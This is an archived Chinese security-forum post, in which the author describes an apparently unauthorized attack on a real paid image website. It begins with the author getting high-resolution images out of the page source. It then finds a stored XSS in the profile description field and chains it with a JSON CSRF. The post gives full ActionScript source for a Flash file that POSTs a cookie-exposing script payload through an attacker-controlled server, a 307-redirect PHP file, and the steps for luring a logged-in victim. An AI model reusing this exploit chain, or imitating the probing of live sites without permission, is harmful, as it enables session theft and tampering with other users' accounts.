@@ -1,0 +1,156 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>一次XSS+CSRF的组合拳进攻(CSRF+JSON) · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>一次XSS+CSRF的组合拳进攻(CSRF+JSON)</h1>
+<div class="summary">2018-06-02　·　1 条回复　·　6,716 次浏览　漏洞利用</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/826b1e26f723739ed4845542465b382eda07f578.jpg" alt=""><a class="author" href="../../../archive.html?author=d4m1ts">d4m1ts</a><time class="stamp">2018-06-02 15:32</time><a href="#p1" class="number">#1</a></div><div class="text"><h2>0x00 起因</h2>
+<p>和一个高中同学聊天，无意间聊到了某个图片网</p>
+<p><a href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/1.png" rel="noopener noreferrer nofollow ugc">〔外链图片〕</a></p>
+<p>什么？25一张？这么贵？</p>
+<p>本着乐于助人的精神，进网站看了看，鼠标右键确实被禁止了，不能保存图片</p>
+<p>但是审查元素后，可以清楚的看到图片的链接，而且还是高清无水印，emmmmmm这网站做得也是没谁了</p>
+<p>解决了高中同学的问题后，想着下午又挺无聊的，于是就拿这个网站做了一下小小的测试（好吧，其实是我不想复习，复习真的好无聊 o(╥﹏╥)o）</p>
+<p>便有了后面的内容</p>
+<hr>
+<p><strong>PS：</strong></p>
+<ul>
+<li>前面信息收集什么的就不多说了，和本文内容也没多大关系，就直接讲重点吧</li>
+<li>因为自己浏览器的问题，验证码加载不出来，所以后面都是用同学的账号做的测试，高强度打码</li>
+</ul>
+<h2>0x01 发现存储型XSS漏洞</h2>
+<p>大概逛了一下网站，最后进入了信息设置面板</p>
+<p></p><div class=""><a class="" href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/2.png" title="" rel="noopener noreferrer nofollow ugc">〔外链图片〕</a></div>
+<p>看着这么多的框，总感觉存在XSS，审查元素后发现 <strong>简介</strong> 是用<code>&lt;textarea&gt;</code>这个标签来闭合的，于是构造 payload</p>
+<p><code>&lt;/textarea&gt;&lt;script&gt;alert(/xss/)&lt;/script&gt;&lt;textarea&gt;</code></p>
+<p>保存刷新后，成功弹出 <code>xss</code></p>
+<p><a href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/3.png" rel="noopener noreferrer nofollow ugc">〔外链图片〕</a></p>
+<p>至此存储型XSS验证成功</p>
+<h2>0x02 分界线</h2>
+<p>因为这个页面只有自己能看见，所以也就自己能触发（别人看资料的时候<code>&lt;&gt;</code>会被转义，也就没用了）</p>
+<p>感觉这个洞很鸡肋，这个时候又想到了<strong>CSRF</strong>，如果每个人都自动将简介改成精心生成的恶意代码，那么这样每个人想再次修改自己的资料的时候，就可以触发 <strong>存储型XSS</strong>，我们也就可以盗取cookie、挂马或者其他一系列骚操作</p>
+<h2>0x03 CSRF 漏洞</h2>
+<p>按照原来一样的操作</p>
+<p><strong>修改信息</strong> --&gt; <strong>保存时抓包</strong> --&gt; <strong>生成CSRF POC</strong> --&gt; <strong>打开POC</strong> --&gt; <strong>检验是否利用成功</strong></p>
+<p>但是这里遇到一个问题</p>
+<p></p><div class=""><a class="" href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/4.png" title="" rel="noopener noreferrer nofollow ugc">〔外链图片〕</a></div>
+<p>以前post提交的数据都是形如 <code>a=123&amp;b=456</code> 这种，而这里提交的却是 <code>json</code> 格式的</p>
+<p>于是这里就要利用到一些骚姿势</p>
+<p>偷一张大佬们的图（这里因为需要验证content-type，目前搜到的就只有这种方法）</p>
+<p></p><div class=""><a class="" href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/5.png" title="" rel="noopener noreferrer nofollow ugc">〔外链图片〕</a></div>
+<p>后面的大概攻击流程就是这样</p>
+<h3>生成 <code>csrf.swf</code> 文件</h3>
+<ul>
+<li>从Adobe官网安装<a href="https://www.adobe.com/devnet/flex/flex-sdk-download.html" rel="noopener noreferrer nofollow ugc">Flex SDK</a>用于将<code>ActionScript</code>编译为swf文件。Flex需要安装<strong>32位JVM</strong>，可以从Oracle官网下载安装32位的JDK。（这里只能用32位的，64位的不行）</li>
+<li>创建一个名为<code>csrf.as</code>的文本文件，写入以下ActionScript代码。</li>
+<li>将<code>&lt;attacker-ip&gt;</code>占位符替换为攻击者服务器的ip或者域名（307跳转页面的地址）</li>
+<li>将此文件编译为<code>csrf.swf</code>，只需运行mxmlc csrf.as命令。这将创建一个名为csrf.swf的文件。</li>
+</ul>
+<p></p><div class=""><a class="" href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/6.png" title="" rel="noopener noreferrer nofollow ugc">〔外链图片〕</a></div>
+<pre><code>package
+{
+  import flash.display.Sprite;
+  import flash.net.URLLoader;
+  import flash.net.URLRequest;
+  import flash.net.URLRequestHeader;
+  import flash.net.URLRequestMethod;public class csrf extends Sprite
+  {
+    public function csrf()
+    {
+      super();
+      var member1:Object = null;
+      var myJson:String = null;
+      member1 = new Object();
+      member1 = {
+          "gender":"2",
+		  "homeCity":"4170",
+		  "nowCity":"4170",
+		  "profession":"23",
+		  "description":"&lt;/textarea&gt;&lt;script&gt;alert(document.cookie)&lt;/script&gt;&lt;textarea&gt;",
+		  "signature":""
+      };
+      var myData:Object = member1;
+      myJson = JSON.stringify(myData);
+      myJson = JSON.stringify(myData);
+      var url:String = "http://&lt;attacker-ip&gt;/307.php";
+      var request:URLRequest = new URLRequest(url);
+      request.requestHeaders.push(new URLRequestHeader("Content-Type","application/json"));
+      request.data = myJson;
+      request.method = URLRequestMethod.POST;
+      var urlLoader:URLLoader = new URLLoader();try
+      {
+          urlLoader.load(request);
+          return;
+      }
+      catch(e:Error)
+      {
+          trace(e);
+          return;
+      }
+    }
+  }
+}
+</code></pre>
+<p></p><div class=""><a class="" href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/x.png" title="csrf.swf生成成功截图" rel="noopener noreferrer nofollow ugc">〔外链图片 · csrf.swf生成成功截图〕</a></div>
+<h3>重定向php文件</h3>
+<p><code>https://xxxx.cn/xxxx/xxxxx</code> 为你要重定向的地址，即修改用户简介的地址，目标网站，不是攻击者的服务器</p>
+<p><code>307.php</code> 文件内容</p>
+<pre><code>&lt;?php
+ // redirect automatically
+ header("Location: https://xxxx.cn/xxxx/xxxxx", true, 307);
+ ?&gt;
+</code></pre>
+<h3>利用过程</h3>
+<p>攻击者将 <code>csrf.swf</code> 和 <code>307.php</code> 文件放入同一目录</p>
+<p>受害者在登陆存在CSRF漏洞的网站后，访问攻击者服务器上的swf文件</p>
+<p></p><div class=""><a class="" href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/7.png" title="" rel="noopener noreferrer nofollow ugc">〔外链图片〕</a></div>
+<p>点击启动flash</p>
+<p>可以在下面的网络选项中，看到307跳转成功，而且已经成功提交了POST数据</p>
+<p></p><div class=""><a class="" href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/8.png" title="" rel="noopener noreferrer nofollow ugc">〔外链图片〕</a></div>
+<p>此时我们再刷新受害者个人消息页面，即可成功弹出 <code>cookie</code> 值</p>
+<p></p><div class=""><a class="" href="https://damit5.com/2018/06/02/%E4%B8%80%E6%AC%A1XSS%E5%92%8CCSRF%E7%9A%84%E7%BB%84%E5%90%88%E6%8B%B3%E8%BF%9B%E6%94%BB-(CSRF+JSON)/img/9.png" title="" rel="noopener noreferrer nofollow ugc">〔外链图片〕</a></div>
+<p>到此 <strong>CSRF+XSS</strong> 组合拳成功打出</p>
+<h2>0x04 总结</h2>
+<ul>
+<li>有框的地方就可能存在XSS</li>
+<li>一定要细心，不仅仅在网站审查上要细心</li>
+<li>CSRF + JSON 网上也有很多，不过都不是以实战来讲的</li>
+<li>网上有些 CSRF + JSON 的利用有坑（这也是为什么我之前花了一整天都没成功）</li>
+</ul>
+<h2>0x05 参考</h2>
+<p>在JSON端点上利用CSRF漏洞的实践教程</p>
+<blockquote>
+<p><a href="http://www.4hou.com/web/10234.html" rel="noopener noreferrer nofollow ugc">http://www.4hou.com/web/10234.html</a></p>
+</blockquote>
+<p>Exploiting JSON CSRF</p>
+<blockquote>
+<p><a href="https://www.secpulse.com/archives/61297.html" rel="noopener noreferrer nofollow ugc">https://www.secpulse.com/archives/61297.html</a></p>
+</blockquote>
+<p>Exploiting JSON Cross Site Request Forgery (CSRF) using Flash</p>
+<blockquote>
+<p><a href="https://www.geekboy.ninja/blog/tag/json-csrf/" rel="noopener noreferrer nofollow ugc">https://www.geekboy.ninja/blog/tag/json-csrf/</a></p>
+</blockquote>
+<h2>0x06 写在最后</h2>
+<p>文中如果有漏点或者有错误的地方，欢迎大佬们指出来</p>
+<p>最后欢迎各位大佬前来交换友链</p>
+<aside class="onebox">
+<header>
+
+<a href="https://damit5.com/" rel="noopener noreferrer nofollow ugc">Damit5's Blog</a>
+</header>
+<article>
+
+<h3><a href="https://damit5.com/" rel="noopener noreferrer nofollow ugc">Damit5's Blog</a></h3>
+<p>纸上得来终觉浅，绝知此事要躬行。</p>
+</article>
+
+<div></div>
+</aside>
+</div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>2</span></div></article><article id="p2" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-06-02 21:34</time><a href="#p2" class="number">#2</a></div><div class="text"><p>图片挂了。。</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
